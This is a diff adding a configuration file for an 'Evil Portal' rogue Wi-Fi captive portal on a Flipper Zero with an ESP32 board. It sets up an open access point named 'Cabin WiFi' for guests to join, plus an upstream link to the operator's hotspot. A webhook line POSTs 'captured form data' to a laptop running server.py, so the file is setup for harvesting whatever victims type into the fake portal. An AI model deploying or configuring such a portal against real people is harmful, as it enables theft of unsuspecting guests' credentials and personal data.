@@ -1,0 +1,25 @@
+# ─────────────────────────────────────────────────
+# Evil Portal — AP + STA Configuration
+# ─────────────────────────────────────────────────
+# Place this file on the Flipper SD card at:
+#   SD Card/apps_data/evil_portal/ap.config.txt
+#
+# AP mode:  Creates the guest-facing WiFi network
+# STA mode: Connects to your upstream network so the
+#           ESP32 can forward data to the web server
+# ─────────────────────────────────────────────────
+
+# --- Access Point (what guests see) ---
+AP_SSID=Cabin WiFi
+AP_PASSWORD=
+
+# --- Station (upstream network for data forwarding) ---
+# Connect the ESP32 to your phone hotspot or local router.
+# The receiving server (server.py) must be on this network.
+STA_SSID=YourHotspotName
+STA_PASSWORD=YourHotspotPassword
+
+# --- Webhook (where to POST captured form data) ---
+# Set this to the IP of the laptop running server.py.
+# Find your IP: ifconfig | grep inet (macOS) or ip addr (Linux)
+WEBHOOK_URL=http://192.168.4.100:8080/register
